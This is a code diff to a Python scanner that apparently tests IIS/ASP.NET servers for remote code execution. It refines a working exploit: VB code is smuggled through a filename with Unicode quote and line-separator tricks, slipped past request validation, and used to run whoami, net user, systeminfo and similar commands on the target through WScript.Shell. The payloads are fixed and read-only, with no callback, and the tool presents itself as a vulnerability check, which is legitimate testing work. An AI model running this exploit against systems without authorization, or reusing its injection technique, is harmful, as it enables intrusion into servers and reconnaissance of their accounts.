@@ -14,14 +14,20 @@ PAYLOADS registry (one entry per mode):
 
   marker       - sets X-Marker to a random nonce and ends the response
                  (default; proves RCE without running anything).
-  exec-proof   - sets X-Marker to "<nonce>|<WindowsIdentity...Name>", i.e. the
+  exec-proof   - sets X-Marker to "<nonce>:<WindowsIdentity...Name>", i.e. the
                  identity string whoami.exe would print. No process is spawned.
-  whoami, whoami-full, hostname, ipconfig, net-user, net-user-admin,
-  systeminfo, hotfix, win-sxs
+  whoami, hostname, ipconfig, net-user, net-user-admin, systeminfo, hotfix
                - execute a fixed, read-only command through
                  WScript.Shell.Exec and put its first output line in X-Marker
-                 as "<nonce>|<output>". No command is accepted from the user,
+                 as "<nonce>:<output>". No command is accepted from the user,
                  no file is written, and there is no shell or network callback.
+
+Payload encoding: ":" separates the nonce from the proof output and "&"
+concatenates, because "|" and "+" anywhere in the request path break the
+exploit on real targets (legacy path check), and "\", "/", "?", "*" are
+rejected by ASP.NET request validation. The decoded VB payload must also stay
+under ~254 characters: it is used as an #ExternalSource filename, and longer
+payloads make the compile fail.
 
 Reliability features: non-marker modes probe each carrier with the exact
 marker PoC first and send the proof only to a carrier that returned the marker,
@@ -60,8 +66,23 @@ OPEN = "\u201c"   # left double quotation mark, used as a VB string delimiter
 CLOSE = "\u201d"  # right double quotation mark
 LS = "\u2028"     # line separator, used as a VB line terminator
 
+
+def _clean_identity(value: str) -> str:
+    """Strip CR artifacts from a proof value read out of X-Marker/body.
+
+    Lines taken from StdOut via ReadAll keep their trailing CR, which the
+    response layer percent-encodes as %0d (wmic even emits %0d%0d). Only a
+    trailing run is stripped so output that legitimately contains the
+    sequence stays intact.
+    """
+    value = re.sub(r"(?:%0d)+\s*$", "", value, flags=re.IGNORECASE)
+    return value.rstrip("\r\n").rstrip()
+
 DEFAULT_DEPTH = 8
-MAX_COMPONENT = 500  # tool-side ceiling for the decoded VB payload (see README)
+# Decoded VB payload ceiling. The payload becomes the #ExternalSource
+# filename; on real targets the compile fails once the decoded component
+# exceeds ~254 characters, so anything longer can never land.
+MAX_COMPONENT = 254
 MAX_BODY = 1 << 20
 MARKER_RE = re.compile(r"^[A-Za-z0-9_-]{12}$")
 COMPONENT_RE = re.compile(r"^[A-Za-z0-9_.-]{1,180}$")
@@ -218,21 +239,34 @@ class Payload:
     proof: str | None = None
     identity_output: bool = False
     identity_label: str = "Execution context"
+    skip_blank: bool = False
+
+    # Separator between the nonce and the proof output inside X-Marker.
+    # "|" cannot be used: on real targets a "|" or "+" anywhere in the
+    # request path breaks the exploit (legacy path check), while "\", "/",
+    # "?" and "*" are rejected by ASP.NET request validation. ":" and "&"
+    # are safe in every tested configuration.
+    SEP = ":"
+    # StdOut access. Some commands (ipconfig, systeminfo, net user, wmic)
+    # print a blank first line, so the first informative line is index 1 of
+    # ReadAll split on vbLf. The trailing CR shows up percent-encoded
+    # (%0d) in X-Marker and is stripped by _clean_identity().
+    PLAIN_READ = ".StdOut.ReadLine"
+    SKIP_READ = ".StdOut.ReadAll.Split(vbLf)(1)"
 
     def component(self, marker: str, max_component: int = MAX_COMPONENT,
                   body_marker: bool = False) -> str:
         """Return the decoded VB payload injected through the filename.
 
-        With body_marker=True the same value that goes into X-Marker is also
-        written into the response body (r.Write), so the check still works
-        behind proxies that strip custom response headers.
+        With body_marker=True the proof value is written into the response
+        body (r.Write) instead of X-Marker, so the check still works behind
+        proxies that strip custom response headers. The body starts with a
+        fullwidth quote, which can never appear in an echoed request URL.
         """
-        if self.command is not None:
-            lines = self._exec_lines(marker, body_marker)
-        elif self.identity_output:
-            lines = self._identity_lines(marker, body_marker)
-        else:
+        if self.command is None and not self.identity_output:
             lines = self._marker_lines(marker, body_marker)
+        else:
+            lines = self._proof_lines(marker, body_marker)
         component = (
             ":" + CLOSE + ",1)" + LS + "#If P=0" + LS + "End Sub" + LS
             + "Shared Sub New" + LS + LS.join(lines) + LS + "End Sub" + LS
@@ -241,7 +275,8 @@ class Payload:
         if len(component) > max_component:
             raise CheckError(
                 f"payload too long ({len(component)} chars > {max_component}); "
-                "the legacy path check would reject it"
+                "the payload is used as an #ExternalSource filename and the "
+                "compile fails above ~254 characters"
             )
         return component
 
@@ -251,82 +286,81 @@ class Payload:
             "r.Headers(" + OPEN + "X-Marker" + CLOSE + ")=" + OPEN + marker + CLOSE,
         ]
         if body_marker:
-            # The quotes around the nonce cannot appear in an echoed request
-            # URL (they are percent-encoded there), so this cannot false-
-            # positive on error pages that reflect the request target.
-            lines.append("r.Write(" + OPEN + marker + CLOSE + ")")
+            # The body gets an ASCII quote prefix via Chr(34): the request URL
+            # percent-encodes every quote (fullwidth ones as %E2%80%9C), so an
+            # error page that echoes the request target can never produce
+            # this exact sequence and false-positive the check.
+            lines.append(
+                "r.Write(Chr(34)&" + OPEN + marker + CLOSE + ")"
+            )
         lines.append("r.End")
         return lines
 
-    def _identity_lines(self, marker: str, body_marker: bool = False) -> list[str]:
-        value = (OPEN + marker + "|" + CLOSE
-                 + "+System.Security.Principal.WindowsIdentity.GetCurrent().Name")
-        return self._emit(value, body_marker)
+    def _proof_value(self, marker: str) -> str:
+        """VB expression for "<nonce>:<proof output>" (no quotes around it)."""
+        head = OPEN + marker + self.SEP + CLOSE
+        if self.command is not None:
+            read = self.SKIP_READ if self.skip_blank else self.PLAIN_READ
+            return (head + "&CreateObject(" + OPEN + "WScript.Shell" + CLOSE
+                    + ").Exec(" + OPEN + self.command + CLOSE + ")" + read)
+        return head + "&System.Security.Principal.WindowsIdentity.GetCurrent().Name"
 
-    def _exec_lines(self, marker: str, body_marker: bool = False) -> list[str]:
-        # Chained late-bound call: ~10 chars shorter than a separate
-        # "Dim e=..." assignment, which is what lets full-path commands fit.
-        value = (OPEN + marker + "|" + CLOSE
-                 + "+CreateObject(" + OPEN + "WScript.Shell" + CLOSE + ").Exec("
-                 + OPEN + self.command + CLOSE + ").StdOut.ReadLine")
-        return self._emit(value, body_marker)
-
-    @staticmethod
-    def _emit(value: str, body_marker: bool) -> list[str]:
-        """Set X-Marker to value; optionally echo it into the body as well."""
-        lines = ["Dim r=HttpContext.Current.Response"]
+    def _proof_lines(self, marker: str, body_marker: bool = False) -> list[str]:
+        value = self._proof_value(marker)
         if body_marker:
-            lines += [
-                "Dim v=" + value,
-                "r.Headers(" + OPEN + "X-Marker" + CLOSE + ")=v",
-                "r.Write(v)",
+            # Body-only proof (shortest form): the value goes to r.Write and
+            # is prefixed with an ASCII quote (Chr(34)) so an error page that
+            # echoes the request URL can never match it (the URL
+            # percent-encodes every quote, fullwidth ones as %E2%80%9C).
+            return [
+                "Dim r=HttpContext.Current.Response:Dim v=" + value
+                + ":r.Write(Chr(34)&v):r.End"
             ]
-        else:
-            lines.append("r.Headers(" + OPEN + "X-Marker" + CLOSE + ")=" + value)
-        lines.append("r.End")
-        return lines
+        return [
+            "Dim r=HttpContext.Current.Response:r.Headers("
+            + OPEN + "X-Marker" + CLOSE + ")=" + value + ":r.End"
+        ]
 
     def matches(self, marker_header: str | None, marker: str) -> bool:
         """Does an X-Marker value constitute a hit for this payload?"""
         if not marker_header:
             return False
         if self.identity_output:
-            return marker_header.startswith(marker + "|")
+            return marker_header.startswith(marker + self.SEP)
         return marker_header == marker
 
     def identity(self, marker_header: str | None, marker: str) -> str | None:
         """Extract the proof output from a matching X-Marker value."""
         if self.identity_output and self.matches(marker_header, marker):
-            return marker_header[len(marker) + 1:]
+            return _clean_identity(marker_header[len(marker) + 1:])
         return None
 
     def body_matches(self, body_text: str | None, marker: str) -> bool:
         """Does the response body carry the marker written by --body-marker?
 
-        Marker mode matches the nonce wrapped in the payload's fullwidth
-        quotes; identity modes match "nonce|", whose pipe is percent-encoded
-        (%7C) in the request URL, so neither can be triggered by an error
-        page that echoes the request target back.
+        Both payload forms write an ASCII quote (Chr(34)) before the nonce.
+        The request URL percent-encodes every quote (fullwidth ones as
+        %E2%80%9C), so an error page that echoes the request target back can
+        never produce this exact sequence and false-positive the check.
         """
         if not body_text:
             return False
         if self.identity_output:
-            return (marker + "|") in body_text
-        return (OPEN + marker + CLOSE) in body_text
+            return ('"' + marker + self.SEP) in body_text
+        return ('"' + marker) in body_text
 
     def body_identity(self, body_text: str | None, marker: str) -> str | None:
         """Extract the proof output from a body written by --body-marker."""
         if not self.identity_output or not body_text:
             return None
-        idx = body_text.find(marker + "|")
+        needle = '"' + marker + self.SEP
+        idx = body_text.find(needle)
         if idx < 0:
             return None
-        rest = body_text[idx + len(marker) + 1:]
+        rest = body_text[idx + len(needle):]
         lines = rest.splitlines()
         line = (lines[0] if lines else rest).strip()
-        if line.endswith(CLOSE):  # strip the fullwidth closing quote
-            line = line[:-1]
-        return line or None
+        return _clean_identity(line) or None
 
     def hit_reason(self) -> str:
         if self.command is not None:
@@ -349,6 +383,13 @@ class Payload:
 
 # Single source of truth for every proof mode. Commands are fixed here; no
 # command is ever accepted from the user. Add new read-only proofs to this table.
+#
+# Command constraints on real targets (all verified against a vulnerable
+# Windows Server 2019 box): the request path must not contain "|", "+", "\",
+# "/" or "?" (legacy path check / ASP.NET request validation), and the
+# decoded payload must stay under ~254 characters, so only short relative
+# commands (System32 is on the app-pool PATH) fit. Absolute-path variants
+# and PowerShell pipelines cannot be expressed within those limits.
 PAYLOADS: dict[str, Payload] = {
     "marker": Payload("marker", "marker-only"),
     "exec-proof": Payload(
@@ -356,82 +397,47 @@ PAYLOADS: dict[str, Payload] = {
         identity_output=True, identity_label="Execution context",
     ),
     "whoami": Payload(
-        "whoami", "whoami.exe (literal command execution proof)",
+        "whoami", "whoami.exe (command execution proof)",
         command="whoami.exe", proof="whoami.exe", identity_output=True,
         identity_label="whoami.exe output",
     ),
-    "whoami-full": Payload(
-        "whoami-full",
-        "whoami.exe (literal command execution proof, absolute path)",
-        command=r"C:\Windows\System32\whoami.exe",
-        proof=r"C:\Windows\System32\whoami.exe", identity_output=True,
-        identity_label="whoami.exe output",
-    ),
     "hostname": Payload(
-        "hostname",
-        "hostname.exe (literal command execution proof, absolute path)",
-        command=r"C:\Windows\System32\hostname.exe",
-        proof="hostname.exe", identity_output=True,
+        "hostname", "hostname.exe (command execution proof)",
+        command="hostname.exe", proof="hostname.exe", identity_output=True,
         identity_label="hostname.exe output",
     ),
     "ipconfig": Payload(
-        "ipconfig",
-        "ipconfig.exe (literal command execution proof, absolute path)",
-        command=r"C:\Windows\System32\ipconfig.exe",
-        proof="ipconfig.exe", identity_output=True,
-        identity_label="ipconfig.exe output",
+        "ipconfig", "ipconfig.exe (command execution proof)",
+        command="ipconfig.exe", proof="ipconfig.exe", identity_output=True,
+        identity_label="ipconfig.exe output", skip_blank=True,
     ),
     "net-user": Payload(
-        "net-user",
-        "net.exe user (literal command execution proof, absolute path)",
-        command=r"C:\Windows\System32\net.exe user",
-        proof="net.exe user", identity_output=True,
-        identity_label="net user output",
+        "net-user", "net user (command execution proof)",
+        command="net user", proof="net user", identity_output=True,
+        identity_label="net user output", skip_blank=True,
     ),
     "net-user-admin": Payload(
-        "net-user-admin",
-        "net.exe user administrator (literal command execution proof)",
-        command=r"C:\Windows\System32\net.exe user administrator",
-        proof="net.exe user administrator", identity_output=True,
-        identity_label="administrator account output",
+        "net-user-admin", "net user administrator (command execution proof)",
+        command="net user administrator", proof="net user administrator",
+        identity_output=True, identity_label="administrator account output",
     ),
     "systeminfo": Payload(
-        "systeminfo",
-        "systeminfo.exe (literal command execution proof, absolute path)",
-        command=r"C:\Windows\System32\systeminfo.exe",
-        proof="systeminfo.exe", identity_output=True,
-        identity_label="systeminfo.exe output",
+        "systeminfo", "systeminfo.exe (command execution proof)",
+        command="systeminfo.exe", proof="systeminfo.exe", identity_output=True,
+        identity_label="systeminfo.exe output", skip_blank=True,
     ),
     "hotfix": Payload(
-        "hotfix",
-        "latest installed hotfix (PowerShell, read-only)",
-        command=(
-            "powershell.exe -NoProfile -Command "
-            "'(Get-HotFix | Sort-Object InstalledOn -Descending | "
-            "Select-Object -First 1).HotFixID'"
-        ),
-        proof="Get-HotFix", identity_output=True,
-        identity_label="latest hotfix",
-    ),
-    "win-sxs": Payload(
-        "win-sxs",
-        "first WinSxS carrier (PowerShell, read-only)",
-        command=(
-            "powershell.exe -NoProfile -Command "
-            "'gci C:\\Windows\\WinSxS -Directory "
-            "-Filter *netfx*aspnet_webadmin* | select -First 1 "
-            "-ExpandProperty Name'"
-        ),
-        proof="Get-ChildItem WinSxS", identity_output=True,
-        identity_label="WinSxS carrier",
+        "hotfix", "installed hotfix list (wmic qfe, read-only)",
+        command="wmic qfe get HotFixID", proof="wmic qfe get HotFixID",
+        identity_output=True, identity_label="first listed hotfix",
+        skip_blank=True,
     ),
 }
 
 
 PROOF_CHOICES = (
-    "marker", "identity", "whoami", "whoami-full",
-    "hostname", "ipconfig", "net-user", "net-user-admin", "systeminfo",
-    "hotfix", "win-sxs",
+    "marker", "identity", "whoami", "hostname", "ipconfig", "net-user",
+    "net-user-admin", "systeminfo", "hotfix",
 )
 
 
@@ -650,6 +656,16 @@ def classify(resp: dict, marker_header: str | None, marker: str,
             "INCONCLUSIVE",
             f"HTTP {status} - the request was likely blocked by a WAF, reverse "
             "proxy, or rate limiter. This is not evidence of patching.",
+            None,
+        )
+    if 500 <= status < 600:
+        return (
+            "INCONCLUSIVE",
+            f"HTTP {status} - the server errored while handling the exploit "
+            "request. On a vulnerable host this happens when the exact same "
+            "payload was already compiled once in the current app-pool "
+            "lifetime (each unique payload compiles once); re-run to draw a "
+            "fresh marker. It is not evidence of patching.",
             None,
         )
     return (
@@ -1087,7 +1103,6 @@ def parse_args(argv=None) -> argparse.Namespace:
             "  %(prog)s https://iis.example.com\n"
             "  %(prog)s --exec-proof https://iis.example.com\n"
             "  %(prog)s --whoami https://iis.example.com\n"
-            "  %(prog)s --whoami-full https://iis.example.com\n"
             "  %(prog)s --proof hostname https://iis.example.com\n"
             "  %(prog)s --paths all --thorough https://iis.example.com\n"
             "  %(prog)s --paranoid --body-marker https://iis.example.com\n"
@@ -1101,7 +1116,7 @@ def parse_args(argv=None) -> argparse.Namespace:
     parser.add_argument("--marker", help="12-character marker value (default: random)")
     parser.add_argument("--proof", choices=PROOF_CHOICES,
                         help="payload/proof mode (default: marker); "
-                             "--exec-proof/--whoami/--whoami-full are aliases")
+                             "--exec-proof/--whoami are aliases")
     parser.add_argument("--exec-proof", action="store_true",
                         help="use the fixed whoami-equivalent execution-context proof "
                              "(read-only; no arbitrary commands)")
@@ -1109,10 +1124,6 @@ def parse_args(argv=None) -> argparse.Namespace:
                         help="execute the literal command whoami.exe on the target and "
                              "return its output in X-Marker (fixed command; no "
                              "arbitrary commands)")
-    parser.add_argument("--whoami-full", action="store_true",
-                        help="like --whoami, but invoke the absolute path "
-                             "C:\\Windows\\System32\\whoami.exe instead of relying on "
-                             "PATH (fixed command)")
     parser.add_argument("--paths", choices=("common", "all"), default="common",
                         help="WinSxS corpus: common (30 paths, default) or all (51 paths)")
     parser.add_argument("--paths-file", help="load a custom WinSxS component list")
@@ -1127,8 +1138,9 @@ def parse_args(argv=None) -> argparse.Namespace:
     parser.add_argument("--max-requests", type=int, default=300,
                         help="safety cap on exploit attempts per target (default: 300)")
     parser.add_argument("--max-component", type=int, default=MAX_COMPONENT,
-                        help="decoded VB payload ceiling (default: 500; values above "
-                             "500 are experimental and unverified)")
+                        help="decoded VB payload ceiling (default: 254). The "
+                             "payload is used as an #ExternalSource filename, so "
+                             "longer payloads fail to compile on the target")
     parser.add_argument("--delay", type=float, default=0.0,
                         help="seconds to sleep between attempts (default: 0)")
     parser.add_argument("--no-stop", action="store_true",
@@ -1173,7 +1185,6 @@ def resolve_mode(args) -> str:
     for mode, attr in (
         ("exec-proof", "exec_proof"),
         ("whoami", "whoami"),
-        ("whoami-full", "whoami_full"),
     ):
         if getattr(args, attr, False):
             requested.append(mode)
@@ -1181,7 +1192,7 @@ def resolve_mode(args) -> str:
     if len(unique) > 1:
         raise CheckError(
             "select only one proof mode "
-            "(--proof/--exec-proof/--whoami/--whoami-full)"
+            "(--proof/--exec-proof/--whoami)"
         )
     return unique[0] if unique else "marker"
 
